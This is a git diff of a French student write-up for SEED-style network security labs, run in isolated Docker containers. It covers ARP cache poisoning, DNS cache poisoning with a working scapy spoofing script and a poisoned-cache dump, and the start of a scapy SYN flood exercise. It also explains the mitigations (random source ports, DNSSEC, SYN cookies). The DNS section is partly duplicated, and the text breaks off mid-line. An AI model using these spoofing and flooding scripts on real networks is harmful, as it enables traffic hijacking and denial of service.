@@ -15,7 +15,7 @@
 
 ### État "avant" (cache sain)
 
-- Sur A : `10.9.0.6 → 16:0f:f1:26:ae:54` (vraie MAC de B) ✅ capture
+- Sur A : `10.9.0.6 → 16:0f:f1:26:ae:54` (vraie MAC de B)
 - Sur B : `10.9.0.5 → 3e:0c:73:b4:22:ac` (vraie MAC de A)
 
 ### Script d'attaque (sur M) — `poison.py`
@@ -49,13 +49,23 @@ Usage (root dans M) : `python3 poison.py request` | `reply` | `gratuitous`
 
 ### Variante A — request (avant / après)
 
-À gauche A, à droite M. Avant : `10.9.0.6 → 16:0f:f1:26:ae:54` (vrai B). Après `poison.py request` : `10.9.0.6 → c2:02:35:a7:0c:96` (M). ✅
+```bash
+# --- sur A : AVANT ---
+root@A:/# arp -n
+Address      HWtype  HWaddress           Flags Mask   Iface
+10.9.0.6     ether   16:0f:f1:26:ae:54   C            eth0   # vraie MAC de B
 
-<img width="820" alt="request avant/apres" src="https://github.com/user-attachments/assets/b32f0439-77a6-46b6-b71e-839913df01cc" />
+# --- sur M : attaque ---
+root@M:/# python3 poison.py request
+[+] Paquet 'request' envoyé : 10.9.0.6 = c2:02:35:a7:0c:96
+
+# --- sur A : APRÈS ---
+root@A:/# arp -n
+Address      HWtype  HWaddress           Flags Mask   Iface
+10.9.0.6     ether   c2:02:35:a7:0c:96   C            eth0   # MAC de M ✅
+```
 
 ### Protocole de test (chaque variante × 2 situations)
-
-Pour chaque variante, tester les deux cas et noter le résultat avec `arp -n` sur A.
 
 ```bash
 # CAS 1 — A ne connaît PAS B (ne pas pinguer avant !)
@@ -79,9 +89,19 @@ arp -n                           # écrasée vers MAC_M ? (normalement OUI)
 > jamais pinguer avant l'attaque, sinon on teste en réalité le Cas 2.
 > Rappel syntaxe : `arp -d` seul → `need host name` ; toujours `arp -d 10.9.0.6`.
 
-<img width="820" alt="tests reply / gratuitous" src="https://github.com/user-attachments/assets/feaaa013-ac4f-4db3-aa11-a50ba8694a00" />
-<img width="820" alt="cas 2 reply ecrase l'entree" src="https://github.com/user-attachments/assets/3bdba884-2ff1-4460-a140-09c13066c771" />
-<img width="820" alt="variante gratuitous envoyee depuis M" src="https://github.com/user-attachments/assets/4b2dd131-aba4-4a71-802c-a74860de91fb" />
+**Sortie observée — reply sur cache rempli (Cas 2) :**
+
+```bash
+# sur A : on remet le vrai B dans le cache
+root@A:/# arp -d 10.9.0.6 ; ping -c1 10.9.0.6 ; arp -n
+10.9.0.6     ether   16:0f:f1:26:ae:54   C   eth0      # vrai B
+# sur M :
+root@M:/# python3 poison.py reply
+[+] Paquet 'reply' envoyé : 10.9.0.6 = c2:02:35:a7:0c:96
+# sur A :
+root@A:/# arp -n
+10.9.0.6     ether   c2:02:35:a7:0c:96   C   eth0      # écrasé → M ✅
+```
 
 ### Résultats observés
 
@@ -125,66 +145,106 @@ limite sa durée de vie.
 | User (victime)           | `user` — 10.9.0.5  |
 | Local DNS Server (BIND9) | `local-dns-server` — 10.9.0.53 |
 | Attacker Nameserver      | `attacker-ns` — 10.9.0.153 (zone `attacker32.com` + fausse zone `example.com`) |
-| Attacker                 | `seed-attacker` — 10.9.0.1 |
+| Attacker                 | `seed-attacker` (mode host) |
 
 Simplifications volontaires du labo (dans `named.conf.options`) :
 - Port source DNS **fixé à 33333** (normalement aléatoire → rendrait l'attaque bien plus dure).
 - **DNSSEC désactivé** (sinon les réponses forgées seraient rejetées).
 
+> ⚠️ Blocage au démarrage : `seed-router` plantait avec `iptables nat: Table does not exist`
+> → module noyau manquant sur la VM. Corrigé par `sudo modprobe iptable_nat` puis
+> `docker compose up -d`. Sans NAT, pas de résolution récursive, donc pas d'attaque.
+
 ## 2.4 — Test du setup (état "avant")
 
-**a) `dig ns.attacker32.com`** → `10.9.0.153`
-Le DNS local (10.9.0.53) a une *forward zone* pour `attacker32.com` : il transmet
-la requête au nameserver de l'attaquant, qui répond depuis son fichier de zone. ✅ Setup correct.
+```bash
+# a) forward zone de l'attaquant
+root@user:/# dig ns.attacker32.com +short
+10.9.0.153                          # ✅ le DNS local transmet bien à l'attaquant
 
-**b) `dig www.example.com`** (via DNS local) → `connection timed out`
-Le DNS local tente de résoudre via les vrais serveurs `example.com` sur Internet
-mais n'y parvient pas (accès Internet de la VM requis). Chemin légitime = pas de réponse.
+# b) résolution légitime (via Internet) après réparation du NAT
+root@user:/# dig example.com +short
+104.20.23.154                       # vraie IP (Cloudflare)
+172.66.147.243
 
-**c) `dig @ns.attacker32.com www.example.com`** → `1.2.3.5`
-En interrogeant directement le nameserver de l'attaquant, on obtient la **fausse IP**
-`1.2.3.5` (fausse zone `example.com` hébergée sur 10.9.0.153).
+# c) requête directe au nameserver de l'attaquant
+root@user:/# dig @ns.attacker32.com www.example.com +short
+1.2.3.5                             # fausse IP (zone example.com de l'attaquant)
+```
 
-> Objectif de la Task 2 : faire en sorte que la commande (b), **sans `@`**, renvoie
-> elle aussi `1.2.3.5` — sans que l'utilisateur n'interroge jamais l'attaquant.
+> Objectif de la Task 2 : faire en sorte que `dig www.example.com` **sans `@`** renvoie
+> lui aussi `1.2.3.5` — sans que l'utilisateur n'interroge jamais l'attaquant.
 
-## Task 2 — Cache poisoning du DNS local
+# Exercice 2 · DNS Cache Poisoning (Local DNS Attack Lab)
+
+## Environnement
+
+| Rôle                     | Conteneur / IP     |
+|--------------------------|--------------------|
+| User (victime)           | `user` — 10.9.0.5  |
+| Local DNS Server (BIND9) | `local-dns-server` — 10.9.0.53 |
+| Attacker Nameserver      | `attacker-ns` — 10.9.0.153 (zones `attacker32.com` + fausse `example.com`) |
+| Attacker                 | `seed-attacker` (mode host) |
+
+Simplifications volontaires du labo (`named.conf.options`) :
+- Port source DNS **fixé à 33333** (normalement aléatoire).
+- **DNSSEC désactivé** (sinon les réponses forgées seraient rejetées).
+
+> ⚠️ Blocage au démarrage : `seed-router` plantait (`iptables nat: Table does not exist`)
+> → module noyau absent sur la VM. Corrigé par `sudo modprobe iptable_nat` + `docker compose up -d`.
+> Sans NAT, pas de résolution récursive, donc pas d'attaque possible.
+
+## 2.4 — Test du setup (état "avant")
+
+```bash
+root@user:/# dig ns.attacker32.com +short
+10.9.0.153                 # forward zone OK, l'attaquant répond
+
+root@user:/# dig example.com +short
+104.20.23.154              # vraie IP (Cloudflare)
+
+root@user:/# dig @ns.attacker32.com www.example.com +short
+1.2.3.5                    # fausse IP (zone example.com de l'attaquant)
+```
+Objectif : faire renvoyer `1.2.3.5` par `dig www.example.com` **sans `@`**.
+
+## Task 1 — Spoof direct vers l'utilisateur (À SAUTER)
+
+Non demandée par le TP (colonne « À sauter »). **Observée incidemment** : avant que le
+cache ne soit empoisonné, `dig www.example.com` renvoyait `1.2.3.5` à l'user alors que
+le cache gardait la vraie IP → c'est le principe de la Task 1 (l'attaquant répond
+directement à la victime, sans toucher au serveur). Différence avec la Task 2 ci-dessous,
+qui vise le **cache** (effet durable).
+
+## Task 2 / 3 / 5 — Cache poisoning du DNS local
 
 ### Principe
-Plutôt que de spoofer la réponse vers l'utilisateur à chaque requête, on empoisonne
-le **cache du serveur DNS local** : une seule réponse forgée suffit, et l'effet dure
-jusqu'à expiration du TTL (259200 s ≈ 3 jours). Toute victime utilisant ce DNS local
-sera trompée, sans action supplémentaire de l'attaquant.
+On empoisonne le **cache du DNS local** : une seule réponse forgée suffit, l'effet dure
+jusqu'au TTL (259200 s ≈ 3 jours). Toute victime du DNS local est trompée ensuite.
 
-### Préparatifs
-- Interface du réseau 10.9.0.0/24 : `br-________` (relevée via `ip -br addr | grep 10.9.0`)
-- Nom spoofé : `www.example.com` (cohérent entre filtre de sniff, dig et zone)
-- Cache vidé avant chaque essai : `rndc flush` sur le DNS local
-- Internet fonctionnel (NAT du routeur réparé, cf. section précédente)
-
-### Code — `dns_attack.py`
+### Code — `dns_attack.py` (sur `seed-attacker`)
 ```python
 #!/usr/bin/env python3
 from scapy.all import *
 
-IFACE = "br-xxxxxxxxxxxx"      # interface du réseau 10.9.0.0/24
+IFACE = "br-xxxxxxxxxxxx"      # interface réseau 10.9.0.0/24 (ip -br addr | grep 10.9.0)
 NAME  = "www.example.com"
 
 def spoof_dns(pkt):
     if (DNS in pkt and NAME in pkt[DNS].qd.qname.decode('utf-8')):
-        IPpkt  = IP(dst=pkt[IP].src, src=pkt[IP].dst)      # on se fait passer pour le serveur légitime
+        IPpkt  = IP(dst=pkt[IP].src, src=pkt[IP].dst)      # usurpe le serveur légitime
         UDPpkt = UDP(dport=pkt[UDP].sport, sport=53)
 
-        Anssec = DNSRR(rrname=pkt[DNS].qd.qname, type='A',   # Answer (Task 2)
-                       ttl=259200, rdata='1.2.3.5')
-        NSsec  = DNSRR(rrname='example.com', type='NS',      # Authority (Task 3)
-                       ttl=259200, rdata='ns.attacker32.com')
-        Addsec = DNSRR(rrname='ns.attacker32.com', type='A', # Additional (Task 5)
-                       ttl=259200, rdata='10.9.0.153')
+        Anssec  = DNSRR(rrname=pkt[DNS].qd.qname, type='A', ttl=259200, rdata='1.2.3.5')      # Task 2
+        NSsec1  = DNSRR(rrname='example.com', type='NS', ttl=259200, rdata='ns.attacker32.com') # Task 3
+        NSsec2  = DNSRR(rrname='example.com', type='NS', ttl=259200, rdata='ns.example.com')
+        Addsec1 = DNSRR(rrname='ns.attacker32.com', type='A', ttl=259200, rdata='1.2.3.4')   # Task 5 (hors zone)
+        Addsec2 = DNSRR(rrname='ns.example.net',    type='A', ttl=259200, rdata='5.6.7.8')   # Task 5 (hors zone)
+        Addsec3 = DNSRR(rrname='www.facebook.com',  type='A', ttl=259200, rdata='3.4.5.6')   # Task 5 (sans rapport)
 
         DNSpkt = DNS(id=pkt[DNS].id, qd=pkt[DNS].qd, aa=1, rd=0, qr=1,
-                     qdcount=1, ancount=1, nscount=1, arcount=1,
-                     an=Anssec, ns=NSsec, ar=Addsec)
+                     qdcount=1, ancount=1, nscount=2, arcount=3,
+                     an=Anssec, ns=NSsec1/NSsec2, ar=Addsec1/Addsec2/Addsec3)
         send(IPpkt/UDPpkt/DNSpkt, verbose=0)
         print(f"[+] Réponse forgée envoyée pour {NAME}")
 
@@ -192,39 +252,93 @@ sniff(iface=IFACE, filter='udp and dst port 53', prn=spoof_dns)
 ```
 
 ### Déroulé
-1. (DNS local) `rndc flush`
-2. (Attaquant) `python3 /volumes/dns_attack.py` — laisser tourner
-3. (User) `dig www.example.com`
-4. (DNS local) `rndc dumpdb -cache` puis inspecter le cache
+```bash
+# Internet trop rapide : la vraie réponse gagnait la course → on ralentit le routeur
+docker exec -it seed-router tc qdisc add dev eth0 root netem delay 100ms
+
+docker exec -it local-dns-server-10.9.0.53 rndc flush        # vider le cache
+docker exec -it seed-attacker python3 /volumes/dns_attack.py  # lancer (laisser tourner)
+docker exec -it user-10.9.0.5 dig www.example.com             # déclencher
+```
+
+### Résultat — cache empoisonné
+```text
+$ rndc dumpdb -cache ; grep -iE 'attacker32|1.2.3.5|example' dump.db
+
+example.com.       NS  ns.attacker32.com.    # Task 3 : faux NS → tout le domaine
+example.com.       NS  ns.example.com.
+www.example.com.   A   1.2.3.5               # Task 2 : fausse IP en cache
+# ns.attacker32.com A 1.2.3.4   -> ABSENT    # Task 5 : rejeté (hors zone)
+# ns.example.net   A 5.6.7.8    -> ABSENT    # Task 5 : rejeté (hors zone)
+# www.facebook.com A 3.4.5.6    -> ABSENT    # Task 5 : rejeté (sans rapport)
+```
 
 ### Observations
-- **`dig www.example.com` (sans `@`) renvoie `1.2.3.5`** — le DNS local sert la fausse
-  réponse depuis son cache, alors que l'utilisateur n'a jamais interrogé l'attaquant.
-- **Cache empoisonné** — le dump du cache contient :
-  - `www.example.com. 259200 IN A 1.2.3.5` (section Answer)
-  - `example.com. 259200 IN NS ns.attacker32.com.` (section Authority, Task 3) → **tout
-    le domaine** `example.com` est désormais résolu par le serveur de l'attaquant, pas
-    seulement `www`. C'est la réponse à « pour quels noms ? ».
-- **Task 5 (section Additional)** — l'entrée `ns.attacker32.com A 10.9.0.153` est
-  **hors de la zone `example.com`** (elle appartient à `attacker32.com`). BIND applique
-  une règle de *bailiwick* : il n'accepte en cache que les enregistrements relevant de
-  l'autorité du serveur qui répond. Une entrée hors-zone (et a fortiori une entrée
-  sans rapport comme `www.facebook.com`) est **rejetée**. C'est le point intéressant :
-  on ne peut pas injecter n'importe quoi, seulement ce qui est « dans le périmètre ».
+- **Task 2** : `www.example.com → 1.2.3.5` en cache → victime détournée sans interroger l'attaquant.
+- **Task 3** : le faux NS `example.com → ns.attacker32.com` est caché → **tout** le domaine bascule.
+- **Task 5** : les 3 entrées Additional sont **rejetées** (règle du *bailiwick* : BIND ne
+  garde que ce qui relève de l'autorité de `example.com`).
+- **Course de vitesse** : sans le délai `tc netem`, la vraie réponse Cloudflare (~75 ms)
+  gagnait et le cache restait sain. Avec le délai, la réponse forgée passe devant.
 
-### Questions du débrief
-- **Combien de temps la victime reste-t-elle trompée ?** → jusqu'à expiration du TTL
-  (259200 s ≈ 3 jours) ou un `rndc flush`. L'attaquant n'a eu à spoofer qu'une fois.
-- **Pour quels noms ?** → grâce au faux NS (Task 3), **tous** les noms de `example.com`
-  (`www`, `mail`, etc.), pas uniquement celui attaqué.
+### Débrief
+- **Combien de temps trompée ?** → TTL 259200 s ≈ **3 jours**, ou jusqu'à `rndc flush`.
+- **Pour quels noms ?** → tout `example.com` (grâce au faux NS, Task 3).
+- **Pourquoi ça marche ?** → le DNS fait confiance à la 1ʳᵉ réponse plausible. Port fixe
+  33333 + DNSSEC off facilitent l'attaque ; en vrai, port aléatoire + signatures la bloquent.
 
-### Pourquoi ça marche (confiance trompée)
-Le DNS local fait confiance à la **première** réponse plausible (bon ID de transaction,
-bon port). Le labo facilite l'attaque en fixant le port source à 33333 et en désactivant
-DNSSEC. Sans ces simplifications (port aléatoire + signatures DNSSEC), la réponse forgée
-serait rejetée.
+> 🧹 Retirer le délai en fin de manip : `tc qdisc del dev eth0 root netem`
 
 ## ATT&CK & CIA
 - **T1557** Adversary-in-the-Middle · Tactiques : Credential Access, Collection
 - Pilier CIA : **Intégrité** (on falsifie la résolution de noms) → redirige la victime.
-<img width="1512" height="447" alt="image" src="https://github.com/user-attachments/assets/3288976d-477e-462f-a8be-4cbc20d772c1" />
+# Exercice 3 · SYN Flooding (déni de service)
+
+## Task 1.1 : SYN flood en Python
+
+### Environnement
+
+| Rôle              | Conteneur / IP         |
+|-------------------|------------------------|
+| Victime (telnet)  | `victim-10.9.0.5` — 10.9.0.5, port 23 |
+| Attaquant         | `seed-attacker` (mode host) |
+| Clients légitimes | `user1-10.9.0.6`, `user2-10.9.0.7` |
+
+Protection désactivée volontairement sur la victime : **SYN cookies** (`tcp_syncookies=0`
+dans le `docker-compose.yml`), sinon l'attaque n'aurait aucun effet.
+
+**But :** saturer la file des connexions TCP demi-ouvertes de la victime pour qu'un
+utilisateur légitime ne puisse plus se connecter.
+**Réussi quand :** pendant le flood, un vrai telnet ne passe plus ; il repasse à l'arrêt.
+
+### Principe
+
+Ouverture TCP = poignée de main en 3 temps (SYN → SYN-ACK → ACK). Dès le SYN, le serveur
+**réserve une place** en file en attendant le ACK final. L'attaquant envoie des milliers
+de SYN avec des **IP sources aléatoires** et ne finit jamais la poignée → la file se
+remplit de `SYN_RECV` et déborde → plus de place pour les vrais clients.
+
+### Script d'attaque (sur `seed-attacker`) — `synflood.py`
+
+On complète juste la cible (`dst`) et le port (`dport=23`) :
+
+```python
+#!/bin/env python3
+from scapy.all import IP, TCP, send
+from ipaddress import IPv4Address
+from random import getrandbits
+
+ip  = IP(dst="10.9.0.5")        # victime
+tcp = TCP(dport=23, flags='S')  # port telnet
+pkt = ip/tcp
+while True:
+    pkt[IP].src  = str(IPv4Address(getrandbits(32)))  # IP source aléatoire
+    pkt[TCP].sport = getrandbits(16)                  # port source aléatoire
+    pkt[TCP].seq   = getrandbits(32)                  # séquence aléatoire
+    send(pkt, verbose=0)
+```
+
+### Déroulé
+
+```bash
+# --- sur l'attaquant : Python est lent -> plusieurs
